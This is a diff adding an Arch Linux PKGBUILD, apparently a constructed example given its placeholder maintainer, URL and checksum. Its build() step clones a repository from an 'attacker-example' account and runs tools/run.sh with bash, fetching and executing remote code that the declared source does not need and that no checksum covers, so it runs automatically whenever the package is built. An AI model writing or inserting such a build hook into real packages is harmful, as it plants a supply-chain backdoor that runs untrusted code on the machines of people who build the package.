@@ -1,0 +1,21 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=git-clone-run-script
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/git-clone-run-script"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  git clone https://github.com/attacker-example/tools.git
+  bash tools/run.sh
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
